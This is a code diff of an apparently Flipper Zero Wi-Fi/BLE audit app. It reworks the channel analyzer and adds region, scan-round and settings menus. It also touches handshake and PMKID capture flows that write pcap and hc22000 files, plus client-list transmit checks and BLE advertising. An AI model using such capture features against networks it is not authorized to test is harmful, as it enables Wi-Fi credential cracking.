 // 5Ghost P8: Channel Analyzer — per-band congestion histogram + best-channel pick.
-// Reuses the AP list from the last "Scan Wifi" (LISTAP fills app->wifiList). Own Canvas
-// View + view model; Left/Right toggles the 2.4GHz / 5GHz band. 128x64. No firmware
-// change — channel/RSSI already arrive in the AP rows.
+// Reuses the AP list from the last LISTAP. When that sweep parsed a CHF row with
+// a non-zero frame count, bar height is b+p+d+x (P2-05). Otherwise bar height is
+// the AP count. Never a percent. Own Canvas view. Left/Right pans. 128x64.
 // ============================================================================
 typedef struct {
-    uint8_t count24[14]; // APs per 2.4GHz channel; indices [1..13]
-    uint8_t max24; // tallest 2.4G channel count (bar scaling)
+    uint16_t count24[14]; // bar weight per 2.4GHz channel; indices [1..13]
+    uint16_t max24; // tallest 2.4G bar (scaling)
     int best24; // recommended non-overlapping 2.4G channel (1/6/11), -1 if none
-    int total24;
-    // 5GHz uses a sparse axis: only channels actually seen, in parallel arrays.
+    int total24; // sum of 2.4G bar weights, not a percent
+    int ap_total; // APs on 1..13 or >14. Header only.
+    // 5GHz uses a sparse axis: only channels with a positive weight, in parallel arrays.
     uint8_t ch5[32]; // distinct 5G channel numbers present (25 legal 20 MHz + headroom)
-    uint8_t cnt5[32]; // AP count per present 5G channel
+    uint16_t cnt5[32]; // bar weight per present 5G channel
     int n5; // number of distinct 5G channels
-    uint8_t max5;
+    uint16_t max5;
     int best5; // least-busy present 5G channel, -1 if none
-    int total5;
+    int total5; // sum of 5G bar weights, not a percent
 } ChannelStats;
 
 typedef struct {
@@ -4721,37 +5647,59 @@ typedef struct {
 #define CHAN_SLOT 16 // px per channel column (fits a 3-digit 5G channel label)
 #define CHAN_VIS  7 // channel columns visible at once
 
+// add is 1 per AP, or the frame total for one channel. Weights are not percents.
+static void channel_note(ChannelStats* s, int ch, int add) {
+    if(add <= 0) return;
+    if(add > 65535) add = 65535;
+    if(ch >= 1 && ch <= 13) {
+        uint32_t sum = (uint32_t)s->count24[ch] + (uint32_t)add;
+        if(sum > 65535u) sum = 65535u;
+        s->count24[ch] = (uint16_t)sum;
+        s->total24 += add;
+        if(s->count24[ch] > s->max24) s->max24 = s->count24[ch];
+    } else if(ch > 14) {
+        s->total5 += add;
+        int j = 0;
+        for(; j < s->n5; j++)
+            if(s->ch5[j] == (uint8_t)ch) break;
+        if(j == s->n5 && s->n5 < (int)sizeof(s->ch5)) {
+            s->ch5[s->n5] = (uint8_t)ch;
+            s->n5++;
+        }
+        if(j < (int)sizeof(s->ch5)) {
+            uint32_t sum = (uint32_t)s->cnt5[j] + (uint32_t)add;
+            if(sum > 65535u) sum = 65535u;
+            s->cnt5[j] = (uint16_t)sum;
+            if(s->cnt5[j] > s->max5) s->max5 = s->cnt5[j];
+        }
+    }
+}
+
 static void channel_compute_stats(ChannelStats* s, Ghost5App* app) {
     memset(s, 0, sizeof(*s));
     s->best24 = -1;
     s->best5 = -1;
     for(int i = 0; i < app->wifiCount; i++) {
         int ch = app->wifiList[i].channel;
-        if(ch >= 1 && ch <= 13) {
-            s->count24[ch]++;
-            s->total24++;
-            if(s->count24[ch] > s->max24) s->max24 = s->count24[ch];
-        } else if(ch > 14) {
-            s->total5++;
-            int j = 0;
-            for(; j < s->n5; j++)
-                if(s->ch5[j] == ch) break;
-            if(j == s->n5 && s->n5 < (int)sizeof(s->ch5)) {
-                s->ch5[s->n5] = ch;
-                s->n5++;
-            }
-            if(j < (int)sizeof(s->ch5)) {
-                s->cnt5[j]++;
-                if(s->cnt5[j] > s->max5) s->max5 = s->cnt5[j];
-            }
-        }
+        if((ch >= 1 && ch <= 13) || ch > 14) s->ap_total++;
     }
-    // Best 2.4G: among 1/6/11, fewest APs within +/-2 channels (~22 MHz overlap). Ties -> lower.
+    if(ghost_chf_use_frames(app)) {
+        for(uint8_t i = 0; i < app->chf_n; i++)
+            channel_note(s, app->chf_ch[i], app->chf_frames[i]);
+    } else {
+        for(int i = 0; i < app->wifiCount; i++)
+            channel_note(s, app->wifiList[i].channel, 1);
+    }
+    // Best 2.4G: among 1/6/11 that the current region may transmit, lowest bar
+    // weight within +/-2 channels (~22 MHz overlap). Weight is frames when CHF
+    // had a count, otherwise AP count. Ties -> lower. Region deletes never add
+    // a candidate.
     if(s->total24 > 0) {
         const int cand[3] = {1, 6, 11};
         int best_cost = 100000;
         for(int k = 0; k < 3; k++) {
             int c = cand[k], cost = 0;
+            if(!g5_audit_valid_tx_ch_for(c, app->region)) continue;
             for(int ch = c - 2; ch <= c + 2; ch++)
                 if(ch >= 1 && ch <= 13) cost += s->count24[ch];
             if(cost < best_cost) {
@@ -4762,7 +5710,8 @@ static void channel_compute_stats(ChannelStats* s, Ghost5App* app) {
     }
     // Sort present 5G channels ascending (insertion sort; n5 <= 32) so the list reads in order.
     for(int a = 1; a < s->n5; a++) {
-        uint8_t kc = s->ch5[a], kn = s->cnt5[a];
+        uint8_t kc = s->ch5[a];
+        uint16_t kn = s->cnt5[a];
         int b = a - 1;
         while(b >= 0 && s->ch5[b] > kc) {
             s->ch5[b + 1] = s->ch5[b];
@@ -4772,10 +5721,13 @@ static void channel_compute_stats(ChannelStats* s, Ghost5App* app) {
         s->ch5[b + 1] = kc;
         s->cnt5[b + 1] = kn;
     }
-    // Best 5G: the least-busy channel we actually saw (5G channels don't overlap). Ties -> lower.
+    // Best 5G: least bar weight among seen channels this region may transmit.
+    // DFS and region-deleted channels stay in the bars and are not suggestions.
+    // Ties -> lower. No legal 5G channel leaves best5 at -1.
     if(s->n5 > 0) {
         int best_cost = 100000;
         for(int j = 0; j < s->n5; j++) {
+            if(!g5_audit_valid_tx_ch_for(s->ch5[j], app->region)) continue;
             if(s->cnt5[j] < best_cost ||
                (s->cnt5[j] == best_cost && s->best5 > 0 && s->ch5[j] < s->best5)) {
                 best_cost = s->cnt5[j];
@@ -4802,12 +5754,14 @@ static void channel_analyzer_draw_callback(Canvas* canvas, void* model) {
     }
 
     char hstat[20]; // -Wformat-truncation headroom for "%d APs"
-    snprintf(hstat, sizeof(hstat), "%d APs", total);
+    snprintf(hstat, sizeof(hstat), "%d APs", s->ap_total);
     ghost_ui_header(canvas, "Channel Map", hstat);
 
     // Unified channel axis: present 2.4G channels, then present 5G channels (already sorted).
-    // One horizontal spectrum; bar height = AP count; Left/Right pans across all channels.
-    uint8_t uch[40], ucnt[40];
+    // Bar height is the weight (frames, or AP count when this sweep had no CHF weight).
+    // Not a percent. Left/Right pans across all channels.
+    uint8_t uch[40];
+    uint16_t ucnt[40];
     bool ubest[40];
     int nu = 0;
     for(int ch = 1; ch <= 13 && nu < 40; ch++) {
@@ -4837,7 +5791,7 @@ static void channel_analyzer_draw_callback(Canvas* canvas, void* model) {
     canvas_set_font(canvas, FontSecondary);
     for(int i = start; i < end; i++) {
         int x = 6 + (i - start) * CHAN_SLOT;
-        int h = 1 + (ucnt[i] * (base_y - top_y)) / maxc;
+        int h = 1 + (int)(((uint32_t)ucnt[i] * (uint32_t)(base_y - top_y)) / (uint32_t)maxc);
         int bw = CHAN_SLOT - 5;
         if(ubest[i])
             canvas_draw_box(canvas, x, base_y - h, bw, h); // filled = recommended
@@ -4857,18 +5811,19 @@ static void channel_analyzer_draw_callback(Canvas* canvas, void* model) {
     if(start > 0) canvas_draw_str(canvas, 0, 33, "<");
     if(end < nu) canvas_draw_str(canvas, 123, 33, ">");
 
-    // footer: per-band best-channel recommendations. With both bands, split the line — 2.4G
-    // left-aligned, 5G right-aligned — so the two numbers spread across the row instead of
-    // crowding into "Best 2.4G:6 5G:40" jammed together (task#12, on-device).
-    if(s->total24 > 0 && s->total5 > 0) {
-        char f24[20], f5[16];
+    // footer: suggestions only. Both bands split the line (task#12). A band with
+    // no region-legal channel is omitted, so a DFS-only scan does not print "5G: -1".
+    const bool show24 = s->best24 > 0;
+    const bool show5 = s->best5 > 0;
+    if(show24 && show5) {
+        char f24[24], f5[16]; // int worst case; -Wformat-truncation
         snprintf(f24, sizeof(f24), "Best 2.4G: %d", s->best24);
         snprintf(f5, sizeof(f5), "5G: %d", s->best5);
         canvas_draw_str(canvas, 2, 63, f24);
         canvas_draw_str(canvas, 124 - canvas_string_width(canvas, f5), 63, f5);
-    } else {
-        char foot[28];
-        if(s->total24 > 0)
+    } else if(show24 || show5) {
+        char foot[32]; // int worst case; -Wformat-truncation
+        if(show24)
             snprintf(foot, sizeof(foot), "Best 2.4G channel %d", s->best24);
         else
             snprintf(foot, sizeof(foot), "Best 5G channel %d", s->best5);
@@ -4901,7 +5856,6 @@ static bool channel_analyzer_input_callback(InputEvent* event, void* context) {
 }
 
 void channel_analyzer_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     with_view_model(
         app->channel_view,
@@ -4989,7 +5943,7 @@ static void ghost_export_ble_csv(Ghost5App* app) {
     ghost_ensure_data_dir(storage);
     DateTime dt;
     furi_hal_rtc_get_datetime(&dt);
-    char path[96];
+    char path[128];
     snprintf(
         path,
         sizeof(path),
@@ -5032,7 +5986,7 @@ static void ghost_export_ble_csv(Ghost5App* app) {
     storage_file_close(file);
     storage_file_free(file);
     furi_record_close(RECORD_STORAGE);
-    ghost_notify_saved(ok);
+    ghost_notify_saved(app, ok);
 }
 
 // BLE list rows: one-char type badge (F=Flipper, A=Find My tracker, blank=plain),
@@ -5327,7 +6281,6 @@ void ble_menu_scene_on_exit(void* context) {
 // bleScanScene: send BLESCAN, block on loading view until BLE:OK (or timeout),
 // then go to the results list. bleListScene: auto-export CSV once + show the list.
 void ble_scan_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
 
     // 5Ghost: a new/refreshed sweep starts selection at the top. Only a Back from the detail
@@ -5357,11 +6310,11 @@ void ble_scan_scene_on_enter(void* context) {
     bleScanFinish = false;
     int times = 0;
     while(bleScanFinish == false && times < 24) {
-        notification_message(app->notif, &seq_scan_pulse);
+        ghost_flipper_led_scan_pulse(app);
         furi_delay_ms(500);
         times++;
     }
-    notification_message(app->notif, &sequence_reset_blue);
+    ghost_flipper_led_reset(app);
     app->ble_scan_timed_out = (bleScanFinish == false);
     app->ble_sweep_done = true;
 
@@ -5377,7 +6330,6 @@ void ble_scan_scene_on_exit(void* context) {
 }
 
 void ble_list_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     if(app->bleCount > 0 && !app->ble_exported) {
         ghost_export_ble_csv(app);
@@ -5485,7 +6437,7 @@ static void ble_info_draw_callback(Canvas* canvas, void* model) {
     const char* kind = (d->type == 'F') ? "Flipper Zero" : (d->type == 'A') ? "Tracker" : "Device";
     canvas_draw_str(canvas, 4, 24, kind);
     char rs[20];
-    snprintf(rs, sizeof(rs), "%d dBm", d->rssi);
+    snprintf(rs, sizeof(rs), "%d RSSI", d->rssi);
     int rw = canvas_string_width(canvas, rs);
     canvas_draw_str(canvas, 126 - rw, 24, rs);
 
@@ -5554,7 +6506,6 @@ static bool ble_info_input_callback(InputEvent* event, void* context) {
 }
 
 void ble_info_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     with_view_model(app->ble_info_view, InfoModel * m, { m->app = app; }, true);
     view_dispatcher_switch_to_view(app->view_dispatcher, bleInfoView);
@@ -5720,7 +6671,6 @@ static bool gatt_view_input_callback(InputEvent* event, void* context) {
 }
 
 void gatt_probe_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
 
     // Clear the previous probe's result so a stale SVC/Device Info/error can't leak into
@@ -5746,11 +6696,11 @@ void gatt_probe_scene_on_enter(void* context) {
     gattProbeFinish = false;
     int times = 0;
     while(gattProbeFinish == false && times < 68) {
-        notification_message(app->notif, &seq_scan_pulse);
+        ghost_flipper_led_scan_pulse(app);
         furi_delay_ms(500);
         times++;
     }
-    notification_message(app->notif, &sequence_reset_blue);
+    ghost_flipper_led_reset(app);
     app->gatt_timed_out = (gattProbeFinish == false);
     if(app->gatt_timed_out && !app->gatt_err[0]) {
         // FAP-side ceiling elapsed with no GATT:OK/ERR:GATT:* ever seen (firmware hang or
@@ -5971,7 +6921,6 @@ static bool ble_raw_view_input_callback(InputEvent* event, void* context) {
 static void bleadv_save_current(Ghost5App* app);
 
 void ble_raw_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
     app->bleadv_note[0] = '\0';
     with_view_model(
@@ -6012,9 +6961,19 @@ typedef struct {
     char label[BLEADV_LABEL_MAX + 1];
 } BleAdvSlot;
 
-static BleAdvSlot bleadv_slots[BLEADV_SLOTS];
-static int bleadv_slot_count;
-static char bleadv_filebuf[BLEADV_SLOTS * 96];
+static BleAdvSlot* bleadv_slots = NULL;
+static int bleadv_slot_count = 0;
+
+static bool bleadv_ensure_slots(void) {
+    if(!bleadv_slots) bleadv_slots = calloc(BLEADV_SLOTS, sizeof(BleAdvSlot));
+    return bleadv_slots != NULL;
+}
+
+static void bleadv_free_slots(void) {
+    free(bleadv_slots);
+    bleadv_slots = NULL;
+    bleadv_slot_count = 0;
+}
 
 static bool bleadv_take_hex(const char* s, size_t n, char* out, size_t out_sz) {
     if(n < 2 || n > BLEADV_HEX_MAX || (n % 2) != 0 || n + 1 > out_sz) return false;
@@ -6044,13 +7003,17 @@ static void bleadv_copy_label(const char* s, char* out, size_t out_sz) {
 
 static void bleadv_load(void) {
     bleadv_slot_count = 0;
+    if(!bleadv_ensure_slots()) return;
+    const size_t filebuf_sz = BLEADV_SLOTS * 96;
+    char* filebuf = malloc(filebuf_sz);
+    if(!filebuf) return;
     Storage* storage = furi_record_open(RECORD_STORAGE);
     File* file = storage_file_alloc(storage);
-    if(storage_file_open(file, BLEADV_PATH, FSAM_READ, FSOM_OPEN_EXISTING)) {
-        size_t n = storage_file_read(file, bleadv_filebuf, sizeof(bleadv_filebuf) - 1);
-        bleadv_filebuf[n] = '\0';
+    if(file && storage_file_open(file, BLEADV_PATH, FSAM_READ, FSOM_OPEN_EXISTING)) {
+        size_t n = storage_file_read(file, filebuf, filebuf_sz - 1);
+        filebuf[n] = '\0';
         storage_file_close(file);
-        char* p = bleadv_filebuf;
+        char* p = filebuf;
         while(*p && bleadv_slot_count < BLEADV_SLOTS) {
             char* eol = strchr(p, '\n');
             if(eol) *eol = '\0';
@@ -6068,8 +7031,9 @@ static void bleadv_load(void) {
             p = eol + 1;
         }
     }
-    storage_file_free(file);
+    if(file) storage_file_free(file);
     furi_record_close(RECORD_STORAGE);
+    free(filebuf);
 }
 
 static void bleadv_save_current(Ghost5App* app) {
@@ -6312,7 +7276,8 @@ bool ble_adv_hex_scene_on_event(void* context, SceneManagerEvent event) {
     return false;
 }
 void ble_adv_hex_scene_on_exit(void* context) {
-    UNUSED(context);
+    Ghost5App* app = context;
+    text_input_reset(app->text_input);
 }
 
 void ble_adv_dur_scene_on_enter(void* context) {
@@ -6395,7 +7360,11 @@ static void sta_list_draw_callback(Canvas* canvas, void* model) {
     }
 
     char title[24];
-    snprintf(title, sizeof(title), "Clients: %d", app->staCount);
+    if(app->selectedWifi >= 0 && app->selectedWifi < app->wifiCount &&
+       g5_ch_cap(app->wifiList[app->selectedWifi].channel) == G5ChDfsRestricted)
+        snprintf(title, sizeof(title), "DFS RX  %d", app->staCount);
+    else
+        snprintf(title, sizeof(title), "Clients: %d", app->staCount);
     ghost_ui_header(canvas, title, NULL);
 
     for(int row = 0; row < GHOST_LIST_ROWS; row++) {
@@ -6511,7 +7480,7 @@ static bool sta_list_input_callback(InputEvent* event, void* context) {
         if(app->selectedWifi >= 0 && app->selectedWifi < app->wifiCount) {
             APDetails* ap = &app->wifiList[app->selectedWifi];
             if(!g5_tx_ch(ap->channel)) {
-                g5_show_rx_only(app);
+                g5_show_ch_block(app, ap->channel);
                 return true;
             }
             char bssid12[13];
@@ -6534,7 +7503,6 @@ static bool sta_list_input_callback(InputEvent* event, void* context) {
 // STA:OK (or timeout), then show the client list. Single fused scene (scan+list),
 // like ble_scan+ble_list but with no separate results scene needed.
 void sta_list_scene_on_enter(void* context) {
-    FURI_LOG_D(TAG, __func__);
     Ghost5App* app = context;
 
     free(app->staList); // fixed-width rows: single free
@@ -6572,11 +7540,11 @@ void sta_list_scene_on_enter(void* context) {
     staScanFinish = false;
     int times = 0;
     while(staScanFinish == false && times < 24) { // ~12s: 8s scan + slack
-        notification_message(app->notif, &seq_scan_pulse);
+        ghost_flipper_led_scan_pulse(app);
         furi_delay_ms(500);
         times++;
     }
-    notification_message(app->notif, &sequence_reset_blue);
+    ghost_flipper_led_reset(app);
     app->sta_scan_timed_out = (staScanFinish == false);
 
     with_view_model(
@@ -6619,7 +7587,7 @@ static void audit_timer_stop(Ghost5App* app) {
     app->audit_wait_ticks = 0;
     app->audit_wait_kind = AUDIT_WAIT_NONE;
     if(app->audit_timer) furi_timer_stop(app->audit_timer);
-    notification_message(app->notif, &sequence_reset_blue);
+    ghost_flipper_led_reset(app);
 }
 
 static void audit_timer_start(Ghost5App* app, int kind, int ticks) {
@@ -6644,99 +7612,45 @@ static void audit_start_listap(Ghost5App* app) {
     ghost_wifi_sweep_begin(app);
     scanFinish = false;
     app->scan_timed_out = false;
-    uart_helper_send(app->uart_helper, "LISTAP\n", 7);
-    audit_timer_start(app, AUDIT_WAIT_LISTAP, AUDIT_LISTAP_TICKS);
+    ghost_listap_begin(app);
+    audit_timer_start(app, AUDIT_WAIT_LISTAP, ghost_listap_wait_ticks(app));
 }
 
 static void audit_write_sidecar(Ghost5App* app) {
     if(!g5_session_id_valid(app->session_id)) return;
-    Storage* storage = furi_record_open(RECORD_STORAGE);
-    ghost_ensure_data_dir(storage);
-    char json_path[112];
-    char scratch[112];
-    // Five basenames live on the heap. This scene already shares the 2KB app stack.
-    char* names = malloc(G5_AUDIT_BASENAME_MAX * 5);
+    char json_path[160];
+    if(!ghost_session_path(
+           app, json_path, sizeof(json_path), G5AuditFileAuditJson, app->session_id))
+        return;
     char* json = malloc(1024);
-    if(!names || !json ||
-       !ghost_capture_dest(
-           storage,
-           json_path,
-           sizeof(json_path),
-           G5AuditFileAuditJson,
-           app->session_id,
-           app->audit_ssid)) {
-        free(names);
-        free(json);
-        furi_record_close(RECORD_STORAGE);
-        return;
-    }
-    char* name_audit = names;
-    char* name_pcap = names + G5_AUDIT_BASENAME_MAX;
-    char* name_capture_json = names + (G5_AUDIT_BASENAME_MAX * 2);
-    char* name_hc = names + (G5_AUDIT_BASENAME_MAX * 3);
-    char* name_pmkid_json = names + (G5_AUDIT_BASENAME_MAX * 4);
-    const bool have_pcap = app->hs_path[0] != '\0';
-    const bool have_capture_json = (app->audit_path == G5AuditPathHs) &&
-                                   ((app->audit_result == G5AuditResultComplete) ||
-                                    (app->audit_result == G5AuditResultPartial));
-    const bool have_hc = app->pmkid_path[0] != '\0';
-    const bool have_pmkid_json = (app->audit_path == G5AuditPathPmkid) && app->pmkid_done;
-    bool names_ok = ghost_store_basename(name_audit, G5_AUDIT_BASENAME_MAX, json_path);
-    if(have_pcap)
-        names_ok = names_ok &&
-                   ghost_store_basename(name_pcap, G5_AUDIT_BASENAME_MAX, app->hs_path);
-    if(names_ok && have_capture_json) {
-        names_ok = ghost_capture_dest(
-                       storage,
-                       scratch,
-                       sizeof(scratch),
-                       G5AuditFileCaptureJson,
-                       app->session_id,
-                       app->hs_ssid) &&
-                   ghost_store_basename(name_capture_json, G5_AUDIT_BASENAME_MAX, scratch);
-    }
-    if(names_ok && have_hc)
-        names_ok = ghost_store_basename(name_hc, G5_AUDIT_BASENAME_MAX, app->pmkid_path);
-    if(names_ok && have_pmkid_json) {
-        names_ok = ghost_capture_dest(
-                       storage,
-                       scratch,
-                       sizeof(scratch),
-                       G5AuditFilePmkidJson,
-                       app->session_id,
-                       app->pmkid_ssid) &&
-                   ghost_store_basename(name_pmkid_json, G5_AUDIT_BASENAME_MAX, scratch);
-    }
-    if(!names_ok) {
-        free(names);
-        free(json);
-        furi_record_close(RECORD_STORAGE);
-        return;
-    }
+    if(!json) return;
+    G5IdentInfo ident;
+    fw_ident_snapshot(app, &ident);
     G5AuditJsonIn in = {
         .session_id = app->session_id,
         .ssid = app->audit_ssid,
         .bssid = app->audit_bssid,
         .channel = app->audit_channel,
         .pmf = app->audit_pmf,
-        .fw_version = app->fw_version,
-        .fw_caps = app->fw_caps,
+        .fw_version = ident.fw_version,
+        .fw_caps = ident.fw_caps,
         .path = app->audit_path,
         .result = app->audit_result,
-        .have_capture_pcap = have_pcap,
-        .have_capture_json = have_capture_json,
-        .have_pmkid_22000 = have_hc,
-        .have_pmkid_json = have_pmkid_json,
-        .artifact_pcap = have_pcap ? name_pcap : NULL,
-        .artifact_capture_json = have_capture_json ? name_capture_json : NULL,
-        .artifact_hc22000 = have_hc ? name_hc : NULL,
-        .artifact_pmkid_json = have_pmkid_json ? name_pmkid_json : NULL,
-        .artifact_audit = name_audit,
+        .have_capture_pcap = app->hs_path[0] != '\0',
+        .have_capture_json = (app->audit_path == G5AuditPathHs) &&
+                             ((app->audit_result == G5AuditResultComplete) ||
+                              (app->audit_result == G5AuditResultPartial)),
+        .have_pmkid_22000 = app->pmkid_path[0] != '\0',
+        .have_pmkid_json = (app->audit_path == G5AuditPathPmkid) && app->pmkid_done,
     };
     const size_t n = g5_audit_build_audit_json(&in, json, 1024);
-    if(n > 0) ghost_evidence_atomic_write(storage, json_path, (const uint8_t*)json, n);
-    furi_record_close(RECORD_STORAGE);
-    free(names);
+    if(n > 0) {
+        Storage* storage = furi_record_open(RECORD_STORAGE);
+        ghost_ensure_data_dir(storage);
+        ghost_mkdir_scan_session(app, storage);
+        ghost_evidence_atomic_write(storage, json_path, (const uint8_t*)json, n);
+        furi_record_close(RECORD_STORAGE);
+    }
     free(json);
 }
 
@@ -6918,6 +7832,7 @@ static void audit_build_menu(Ghost5App* app) {
         } else {
             snprintf(temp, sizeof(temp), "%s", ssid);
         }
+        g5_note_dfs_row(temp, sizeof(temp), app->wifiList[i].channel);
         submenu_add_item(app->submenu, temp, i, audit_ap_item_callback, app);
     }
     /* submenu_set_selected_item takes the item index, not visual row.
@@ -6955,8 +7870,9 @@ bool audit_select_scene_on_event(void* context, SceneManagerEvent event) {
     }
     if(event.type == SceneManagerEventTypeCustom && event.event == GHOST_EVT_AUDIT_TICK) {
         if(app->audit_wait_kind != AUDIT_WAIT_LISTAP) return true;
-        notification_message(app->notif, &seq_scan_pulse);
+        ghost_flipper_led_scan_pulse(app);
         if(scanFinish) {
+            ghost_listap_finish_rows(app);
             audit_timer_stop(app);
             app->scan_timed_out = false;
             ghost_wifi_sweep_finish(app);
@@ -6965,6 +7881,7 @@ bool audit_select_scene_on_event(void* context, SceneManagerEvent event) {
         }
         if(app->audit_wait_ticks > 0) app->audit_wait_ticks--;
         if(app->audit_wait_ticks == 0) {
+            ghost_listap_finish_rows(app);
             audit_timer_stop(app);
             app->scan_timed_out = true;
             ghost_wifi_sweep_finish(app);
@@ -6979,9 +7896,18 @@ void audit_select_scene_on_exit(void* context) {
     Ghost5App* app = context;
     if(app->audit_wait_kind == AUDIT_WAIT_LISTAP) {
         uart_helper_send(app->uart_helper, "STOP\n", 5);
+        ghost_listap_finish_rows(app);
     }
     audit_timer_stop(app);
     submenu_reset(app->submenu);
+}
+
+static const char* g5_audit_ui_result(const Ghost5App* app) {
+    if(app->audit_result == G5AuditResultUnsupported) {
+        const G5ChCap cap = g5_ch_cap(app->audit_channel);
+        if(cap != G5ChActiveTx && cap != G5ChActiveTxUnscoped) return g5_ch_block_short(cap);
+    }
+    return g5_audit_result_label(app->audit_result);
 }
 
 static void audit_draw(Ghost5App* app) {
@@ -6993,13 +7919,7 @@ static void audit_draw(Ghost5App* app) {
     widget_add_string_element(app->widget, 64, 16, AlignCenter, AlignTop, FontSecondary, line);
     if(app->audit_done) {
         widget_add_string_element(
-            app->widget,
-            64,
-            32,
-            AlignCenter,
-            AlignTop,
-            FontSecondary,
-            g5_audit_result_label(app->audit_result));
+            app->widget, 64, 32, AlignCenter, AlignTop, FontSecondary, g5_audit_ui_result(app));
         if(app->hs_path[0]) {
             const char* fn = strrchr(app->hs_path, '/');
             fn = fn ? fn + 1 : app->hs_path;
@@ -7012,7 +7932,7 @@ static void audit_draw(Ghost5App* app) {
                 app->widget, 0, 42, 128, 22, AlignLeft, AlignTop, fn, false);
         } else {
             const char* path = g5_audit_path_name(app->audit_path);
-            if(path[0]) {
+            if(path[0] && strcmp(path, "none") != 0) {
                 widget_add_string_element(
                     app->widget, 64, 46, AlignCenter, AlignTop, FontSecondary, path);
             }
@@ -7102,7 +8022,7 @@ bool audit_run_scene_on_event(void* context, SceneManagerEvent event) {
             return true;
         }
         if(app->audit_wait_kind != AUDIT_WAIT_STASCAN) return true;
-        notification_message(app->notif, &seq_scan_pulse);
+        ghost_flipper_led_scan_pulse(app);
         if(staScanFinish) {
             audit_timer_stop(app);
             G5AuditFacts facts = {
@@ -7198,6 +8118,9 @@ static void wifi_menu_cb(void* context, uint32_t index) {
     case WifiHubPmkid:
         dest = pmkidSelectScene;
         break;
+    case WifiHubRounds:
+        dest = scanRoundsScene;
+        break;
     default:
         return;
     }
@@ -7222,6 +8145,9 @@ void wifi_menu_scene_on_enter(void* context) {
         submenu_add_item(app->submenu, "Handshake", WifiHubHandshake, wifi_menu_cb, app);
         submenu_add_item(app->submenu, "PMKID", WifiHubPmkid, wifi_menu_cb, app);
     }
+    static char rounds_label[12];
+    snprintf(rounds_label, sizeof(rounds_label), "Rounds %d", ghost_scan_rounds(app));
+    submenu_add_item(app->submenu, rounds_label, WifiHubRounds, wifi_menu_cb, app);
     // Home entry sets this to Scan now. A child Back keeps the row that opened it.
     // A missing id (AP list hidden after a failed rescan) leaves the cursor on row 0.
     submenu_set_selected_item(app->submenu, app->wifi_hub_sel);
@@ -7236,6 +8162,212 @@ bool wifi_menu_scene_on_event(void* context, SceneManagerEvent event) {
 
 void wifi_menu_scene_on_exit(void* context) {
     UNUSED(context);
+}
+
+static void region_menu_cb(void* context, uint32_t index) {
+    Ghost5App* app = context;
+    if(index > (uint32_t)G5AuditRegionJp) return;
+    if(!ghost_region_save(app, (int)index)) return;
+    ghost_region_send_if_connected(app);
+    scene_manager_previous_scene(app->scene_manager);
+}
+
+void region_scene_on_enter(void* context) {
+    Ghost5App* app = context;
+    submenu_reset(app->submenu);
+    submenu_set_header(app->submenu, "Region");
+    submenu_add_item(app->submenu, "LAB", G5AuditRegionLab, region_menu_cb, app);
+    submenu_add_item(app->submenu, "US", G5AuditRegionUs, region_menu_cb, app);
+    submenu_add_item(app->submenu, "EU", G5AuditRegionEu, region_menu_cb, app);
+    submenu_add_item(app->submenu, "JP", G5AuditRegionJp, region_menu_cb, app);
+    submenu_set_selected_item(app->submenu, (uint32_t)app->region);
+    view_dispatcher_switch_to_view(app->view_dispatcher, beaconListView);
+}
+
+bool region_scene_on_event(void* context, SceneManagerEvent event) {
+    UNUSED(context);
+    UNUSED(event);
+    return false;
+}
+
+void region_scene_on_exit(void* context) {
+    Ghost5App* app = context;
+    submenu_reset(app->submenu);
+}
+
+static void scan_rounds_menu_cb(void* context, uint32_t index) {
+    Ghost5App* app = context;
+    if(index != 1 && index != 3) return;
+    app->scan_rounds = (int)index;
+    scene_manager_previous_scene(app->scene_manager);
+}
+
+void scan_rounds_scene_on_enter(void* context) {
+    Ghost5App* app = context;
+    submenu_reset(app->submenu);
+    submenu_set_header(app->submenu, "Scan rounds");
+    submenu_add_item(app->submenu, "1 round", 1, scan_rounds_menu_cb, app);
+    submenu_add_item(app->submenu, "3 rounds", 3, scan_rounds_menu_cb, app);
+    submenu_set_selected_item(app->submenu, (uint32_t)ghost_scan_rounds(app));
+    view_dispatcher_switch_to_view(app->view_dispatcher, beaconListView);
+}
+
+bool scan_rounds_scene_on_event(void* context, SceneManagerEvent event) {
+    UNUSED(context);
+    UNUSED(event);
+    return false;
+}
+
+void scan_rounds_scene_on_exit(void* context) {
+    Ghost5App* app = context;
+    submenu_reset(app->submenu);
+}
+
+enum {
+    SettingsMenuRegion = 0,
+    SettingsMenuRgbLed = 1,
+    SettingsMenuScanRounds = 2,
+};
+
+static void settings_menu_cb(void* context, uint32_t index) {
+    Ghost5App* app = context;
+    scene_manager_set_scene_state(app->scene_manager, settingsMenuScene, index);
+    if(index == SettingsMenuRegion) {
+        scene_manager_next_scene(app->scene_manager, regionScene);
+    } else if(index == SettingsMenuRgbLed) {
+        scene_manager_next_scene(app->scene_manager, rgbSettingsScene);
+    } else if(index == SettingsMenuScanRounds) {
+        scene_manager_next_scene(app->scene_manager, scanRoundsScene);
+    }
+}
+
+void settings_menu_scene_on_enter(void* context) {
+    Ghost5App* app = context;
+    submenu_reset(app->submenu);
+    submenu_set_header(app->submenu, "Settings");
+    submenu_add_item(app->submenu, "Region", SettingsMenuRegion, settings_menu_cb, app);
+    submenu_add_item(app->submenu, "RGB LED", SettingsMenuRgbLed, settings_menu_cb, app);
+    submenu_add_item(app->submenu, "Scan Rounds", SettingsMenuScanRounds, settings_menu_cb, app);
+    submenu_set_selected_item(
+        app->submenu, scene_manager_get_scene_state(app->scene_manager, settingsMenuScene));
+    view_dispatcher_switch_to_view(app->view_dispatcher, beaconListView);
+}
+
+bool settings_menu_scene_on_event(void* context, SceneManagerEvent event) {
+    UNUSED(context);
+    UNUSED(event);
+    return false;
+}
+
+void settings_menu_scene_on_exit(void* context) {
+    Ghost5App* app = context;
+    submenu_reset(app->submenu);
+}
+
+static void rgb_theme_change_cb(VariableItem* item) {
+    Ghost5App* app = variable_item_get_context(item);
+    uint8_t idx = variable_item_get_current_value_index(item);
+    if(idx >= G5_RGB_THEME_COUNT) idx = G5_RGB_THEME_GHOST;
